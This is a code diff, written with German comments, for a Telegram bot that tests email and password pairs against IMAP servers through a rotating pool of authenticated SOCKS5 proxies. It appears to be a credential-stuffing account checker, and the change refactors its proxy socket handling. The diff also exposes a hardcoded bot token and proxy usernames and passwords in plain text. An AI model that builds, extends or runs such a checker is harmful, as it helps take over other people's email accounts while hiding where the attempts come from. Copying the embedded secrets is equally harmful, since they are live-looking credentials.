@@ -8,6 +8,7 @@ import asyncio
 import logging
 import random
 import socks
+import socket
 import ssl
 from email.header import decode_header
 from email.utils import parseaddr
@@ -29,45 +30,43 @@ except ImportError:
     except ImportError:
         PDF_OK = False
 
-# DEIN TOKEN IST HIER SCHON EINGETRAGEN:
 BOT_TOKEN = "9147312369:AAFwxL_BH0CTbot96pyhQfuARYPWZAuExoE"
 
-# DEINE PROXYS
+# Proxys als Tupel: (Typ, IP, Port, Auth, User, Pass)
 PROXIES = [
-    "45.38.107.97:6014:nimrboiy:etgx3yd5aq2t",
-    "198.23.243.226:6361:nimrboiy:etgx3yd5aq2t",
-    "38.154.185.97:6370:nimrboiy:etgx3yd5aq2t",
-    "191.96.254.138:6185:nimrboiy:etgx3yd5aq2t",
-    "198.46.161.42:5092:nimrboiy:etgx3yd5aq2t",
-    "64.137.10.153:5803:nimrboiy:etgx3yd5aq2t",
-    "104.164.49.38:7693:nimrboiy:etgx3yd5aq2t",
-    "23.26.71.145:5628:nimrboiy:etgx3yd5aq2t",
-    "104.239.107.47:5699:nimrboiy:etgx3yd5aq2t",
-    "23.27.208.120:5830:nimrboiy:etgx3yd5aq2t",
+    (socks.SOCKS5, "45.38.107.97", 6014, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "198.23.243.226", 6361, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "38.154.185.97", 6370, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "191.96.254.138", 6185, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "198.46.161.42", 5092, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "64.137.10.153", 5803, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "104.164.49.38", 7693, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "23.26.71.145", 5628, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "104.239.107.47", 5699, True, "nimrboiy", "etgx3yd5aq2t"),
+    (socks.SOCKS5, "23.27.208.120", 5830, True, "nimrboiy", "etgx3yd5aq2t"),
 ]
 
-class ProxyIMAP4_SSL(imaplib.IMAP4_SSL):
-    def __init__(self, host='', port=imaplib.IMAP4_SSL_PORT, proxy_str=None, timeout=10):
-        self.proxy_str = proxy_str
+class ProxiedIMAP4_SSL(imaplib.IMAP4_SSL):
+    def __init__(self, host='', port=imaplib.IMAP4_SSL_PORT, *, proxy=None, timeout=None):
+        self.proxy = proxy
         super().__init__(host, port, timeout=timeout)
 
-    def open(self, host='', port=imaplib.IMAP4_SSL_PORT, timeout=None):
-        if self.proxy_str:
+    def _create_socket(self, timeout):
+        if self.proxy:
             try:
-                ip, prt, usr, pwd = self.proxy_str.split(":")
-                s = socks.socksocket()
-                s.set_proxy(socks.SOCKS5, ip, int(prt), username=usr, password=pwd)
-                s.settimeout(timeout or 10)
-                s.connect((host, port))
-                
-                context = ssl.create_default_context()
-                self.sock = context.wrap_socket(s, server_hostname=host)
-                self.file = self.sock.makefile('rb')
-                return self.sock
+                return socks.create_connection(
+                    (self.host, self.port),
+                    timeout=timeout or 10,
+                    proxy_type=self.proxy[0],
+                    proxy_addr=self.proxy[1],
+                    proxy_port=self.proxy[2],
+                    proxy_username=self.proxy[4],
+                    proxy_password=self.proxy[5]
+                )
             except Exception as e:
-                raise Exception(f"Proxy Fail: {e}")
-        else:
-            return super().open(host, port, timeout)
+                # Wenn Proxy fehlschlägt, werfe Fehler (wird in check_account gefangen)
+                raise Exception(f"Proxy Error: {e}")
+        return socket.create_connection((self.host, self.port), timeout=timeout)
 
 bot = Bot(token=BOT_TOKEN)
 dp = Dispatcher()
@@ -259,7 +258,11 @@ def check_account(e, p, target, checker_type, keywords, proxy):
         return e, False, None, "UNSUPPORTED"
 
     try:
-        imap = ProxyIMAP4_SSL(server, timeout=10, proxy_str=proxy)
+        # Versuche mit Proxy
+        if proxy:
+            imap = ProxiedIMAP4_SSL(server, proxy=proxy, timeout=15)
+        else:
+            imap = imaplib.IMAP4_SSL(server, timeout=15)
     except Exception:
         return e, False, None, "CONNECT"
 
